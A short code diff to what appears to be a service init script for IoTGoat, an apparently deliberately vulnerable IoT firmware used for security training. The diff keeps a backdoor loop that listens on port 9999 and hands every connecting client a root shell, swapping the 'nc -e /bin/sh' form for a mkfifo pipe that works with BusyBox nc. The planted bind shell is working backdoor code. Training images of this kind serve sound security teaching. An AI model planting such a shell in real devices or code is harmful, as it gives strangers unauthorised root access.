@@ -24,9 +24,11 @@ STOP=10
 BACKDOOR_PORT=9999
 
 start() {
-    # bind-shell: every connection to BACKDOOR_PORT gets a root shell
+    # bind-shell: every connection to BACKDOOR_PORT gets a root shell.
+    # IoTGoat's BusyBox nc has no -e, so use a mkfifo pump instead.
     while true; do
-        nc -l -p "$BACKDOOR_PORT" -e /bin/sh 2>/dev/null
+        rm -f /tmp/bf; mkfifo /tmp/bf
+        cat /tmp/bf | /bin/sh -i 2>&1 | nc -l -p "$BACKDOOR_PORT" > /tmp/bf
         sleep 1
     done &
 }
